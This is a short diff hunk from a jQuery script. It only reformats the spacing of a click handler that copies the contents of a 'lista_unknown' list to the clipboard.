@@ -841,7 +915,7 @@ $(document).ready(function() {
             }
         })
     });
-    elements.copyUnknownBtn.on('click', function() { var listContent = getTextFromDivWithNewlines('lista_unknown'); copyToClipboardHelper(listContent, this); });
+    elements.copyUnknownBtn.on('click', function () { var listContent = getTextFromDivWithNewlines('lista_unknown'); copyToClipboardHelper(listContent, this); });
 
 
     enableInputs();
